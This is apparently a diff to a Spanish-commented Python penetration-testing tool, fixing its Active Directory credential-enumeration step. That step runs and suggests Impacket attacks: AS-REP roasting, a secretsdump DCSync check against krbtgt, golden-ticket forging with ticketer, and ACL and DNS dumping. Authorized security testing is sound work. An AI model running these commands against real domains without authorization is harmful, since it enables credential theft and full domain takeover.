-            _why = "timeout" if rc is None else (_tool_error_line(out) or "ni hashes ni «No entries found» en la salida")
+            # KRB-11: si el bind LDAP inicial falla, GetUserSPNs/GetNPUsers caen al plan B
+            # ("Cannot authenticate X, getting its TGT") que SOLO prueba la cuenta X dada —
+            # no imprime el error real del bind (52e), queda como mucho "check the hostname
+            # and IP address of KDC" (ni eso sin -dc-host). _tool_error_line citaba ESE texto
+            # genérico como si fuera "el motivo", dando un mensaje confuso que no explica
+            # que el resto del dominio no se tocó. Mensaje propio: deja claro qué se comprobó
+            # de verdad y qué no.
+            _canm = re.search(r"Cannot authenticate (\S+)", out or "")
+            if _canm:
+                _why = f"el bind LDAP falló; solo se comprobó {_canm.group(1)}, el resto del dominio NO"
+            else:
+                _why = "timeout" if rc is None else (_tool_error_line(out) or "ni hashes ni «No entries found» en la salida")
             res["findings"].append(("media",
                 f"LDAP (cred {u}): AS-REP roast (GetNPUsers) NO CONCLUYENTE — «{mask(_why)}». NO significa que no "
                 "haya cuentas sin preauth: repite a mano el comando del paso"))
@@ -22294,8 +22505,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # 'read' es la acción por defecto, el objetivo va con -target/-target-dn.
     if domain:
         dom_dn = ",".join(f"DC={p}" for p in domain.split("."))
-        dacl_hs = "-hashes *** " if is_hash else ""
-        dacl_krb = "-k " if use_krb else ""
+        dacl_hs = f"-hashes {_sec_disp(secret, True)} " if is_hash else ""   # LDAP-7: hash real, no '***' literal
+        # LDAP-6/KRB-6: dacledit.py pasa por init_ldap_session (examples/utils.py) — sin
+        # '-dc-host' llama a _get_machine_name (login SMB nulo), que falla con NTLM
+        # desactivado ("Probably NTLM is disabled... -dc-host").
+        dacl_krb = (f"-k -dc-host {dc_host} " if (use_krb and dc_host) else ("-k " if use_krb else ""))
         res["next"].append(
             f"{_impacket_suggest_bin('dacledit')} -target 'Domain Admins' {dacl_hs}{dacl_krb}{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
             f"-dc-ip {ip}   # ACL de 'Domain Admins' — repite cambiando -target por "
@@ -22336,7 +22550,9 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # use_krb (NTLM restringido en el DC): mismo arreglo que GetUserSPNs/GetNPUsers arriba —
         # sin '-k' aquí secretsdump negocia NTLM y falla, y el DCSync-check se reportaba en
         # silencio como "sin derechos" (falso negativo) en vez de "no se pudo comprobar".
-        auth_s = (["-hashes", _impacket_hashes(secret)] if is_hash else []) + (["-k"] if use_krb else [])
+        # LDAP-13: mismo arreglo de contraseña vacía que GetUserSPNs/GetNPUsers arriba (secretsdump
+        # también hace getpass() si password=='' sin -hashes/-no-pass — se queda esperando teclado).
+        auth_s = _impacket_hashes_args(secret, is_hash) + (["-k"] if use_krb else [])
         # use_krb: secretsdump hace kerberosLogin y pide el SPN 'cifs/<nombre tras @>'. Si ahí va
         # la IP, el SPN 'cifs/10.x.x.x' NO existe en el KDC y la conexión falla ANTES de replicar
         # nada → el DCSync-check se reportaba como "no se pudo comprobar" aun con la credencial
@@ -22349,7 +22565,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         _sd_dcip_shown = f"-dc-ip {ip} " if use_krb else ""
         real_target = f"{domain}/{u}:{'' if is_hash else (secret or '')}@{_sd_host}"
         shown_target = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{_sd_host}"
-        shown_hs = "-hashes *** " if is_hash else ""   # misma convención que GetUserSPNs/GetNPUsers
+        _sd_empty_pw = not is_hash and secret == ""
+        # LDAP-7 + LDAP-13: hash real (--hide-secrets lo enmascara); con contraseña vacía se
+        # muestra el '-hashes' de la cadena vacía que de verdad se ejecuta (arriba).
+        shown_hs = (f"-hashes {_sec_disp(_NT_HASH_EMPTY if _sd_empty_pw else secret, True)} "
+                    if (is_hash or _sd_empty_pw) else "")
         shown_krb = "-k " if use_krb else ""
         rc, out = _run_capture_retry(
             [secretsdump] + auth_s + _sd_dcip + ["-just-dc-user", "krbtgt", "-target-ip", ip, real_target],
@@ -22378,7 +22598,10 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # usar — con el hash de krbtgt YA puesto. Antes solo se nombraba 'ticketer.py' sin el
             # comando entero; faltaban el SID del dominio (cómo sacarlo) y el paso de USAR el ticket.
             res["next"].append(
-                f"impacket-lookupsid {shown_krb}{shown_target}   # saca el SID del dominio (1ª línea: "
+                # LDAP-7/KRB-8: con is_hash, shown_target NO lleva contraseña (_url_sec la deja
+                # vacía) — sin '-hashes' aquí, lookupsid.py autentica con contraseña VACÍA y la
+                # PIDE por teclado (examples/lookupsid.py: getpass si no hay -hashes/-no-pass).
+                f"impacket-lookupsid {shown_hs}{shown_krb}{shown_target}   # saca el SID del dominio (1ª línea: "
                 "'[*] Domain SID is: S-1-5-21-…') — ticketer lo necesita para forjar el ticket")
             res["next"].append(
                 f"impacket-ticketer -nthash {krbtgt_hash} -domain-sid DOMAIN_SID -domain {domain} "
@@ -22445,7 +22668,12 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         dns_outfile = str(base / "adidnsdump_records.csv") if base else "adidnsdump_records.csv"
         adns_pw = _impacket_hashes(secret) if is_hash else (secret or "")
         adns_krb = ["-k", "-dc-ip", ip] if use_krb else []
-        adns_host = f"ldap://{dc_host}" if use_krb else f"ldap://{ip}"
+        # LDAP-1/KRB-2/RETRO-20: con -k, dnsdump.py (adidnsdump 1.5.0) usa el 'host' TAL CUAL para
+        # pedir el SPN ('ldap/%s' % args.host) — con 'ldap://FQDN' pide 'ldap/ldap://FQDN', que no
+        # existe en el KDC y revienta con "Could not bind... list index out of range" (reproducido
+        # contra ldap3_ad_auth 0.1.1). El FQDN pelado (sin esquema) da el SPN correcto; ldap3.Server
+        # lo acepta igual (mismo host, puerto 389). El arreglo de la 2.39.2 solo tocó esto a medias.
+        adns_host = dc_host if use_krb else f"ldap://{ip}"
         adns_krb_shown = f"-k -dc-ip {ip} " if use_krb else ""
         # Borra un CSV de una ejecución/--resume anterior: si adidnsdump falla ahora, no se deben
         # informar como actuales registros viejos (auditoría E4).
@@ -22474,11 +22702,28 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             more = f" (+{len(dns_recs) - 8} más)" if len(dns_recs) > 8 else ""
             res["findings"].append(("info",
                 f"LDAP (cred {u}): adidnsdump — {len(dns_recs)} registro(s) DNS interno(s) → {dns_outfile} — {sample}{more}"))
+            # LDAP-10: las filas 'oculto' SÍ traen un nombre real (ver _parse_adidnsdump_csv) —
+            # se avisa por separado para que no se lean como "0 registros" cuando el CSV tiene
+            # nombres de equipos sin resolver. Resolverlos es solo lectura DNS (dig), contra el
+            # propio DC — ya dependencia existente de palantir (fp_dns), sin herramienta nueva.
+            hidden = [n for t, n, _v in dns_recs if t == "oculto"]
+            if hidden:
+                res["findings"].append(("info",
+                    f"LDAP (cred {u}): adidnsdump — {len(hidden)} nombre(s) DNS oculto(s) (sin resolver): "
+                    + ", ".join(hidden[:8]) + (" …" if len(hidden) > 8 else "")))
+                res["next"].append(
+                    f"dig @{ip} {hidden[0]}.{domain or 'DOMINIO'}   # resuelve a mano los nombres DNS "
+                    "ocultos de arriba contra el propio DC (solo lectura)")
+        elif _adout:
+            # Bind fallido (NTLM restringido pero sin dc_host, credencial rechazada…): se dice
+            # explícitamente que el DNS interno no se comprobó, no se deja como "0 registros" mudo.
+            res["findings"].append(("info",
+                f"LDAP (cred {u}): DNS interno NO comprobado — adidnsdump falló: «{_tool_error_line(_adout) or mask(_adout)[:200]}»"))
     elif adidnsdump and domain and use_krb and not dc_host:
         res["next"].append(
-            f"adidnsdump -u {shlex.quote(adns_user)} -p *** -k -dc-ip {ip} ldap://FQDN-DEL-DC   # DNS interno vía "
-            "LDAP por Kerberos (NTLM restringido en el DC) — sustituye FQDN-DEL-DC por el nombre del DC "
-            "(Kerberos exige el FQDN, no la IP)")
+            f"adidnsdump -u {shlex.quote(adns_user)} -p *** -k -dc-ip {ip} FQDN-DEL-DC   # DNS interno vía "
+            "LDAP por Kerberos (NTLM restringido en el DC) — sustituye FQDN-DEL-DC por el nombre del DC, "
+            "SIN 'ldap://' delante (Kerberos exige el FQDN pelado para el SPN, no una URL ni la IP)")
     elif adidnsdump and not domain:
         res["next"].append(
             f"adidnsdump -u DOMINIO\\\\{shlex.quote(u)} -p *** ldap://{ip}   # DNS interno vía LDAP — "
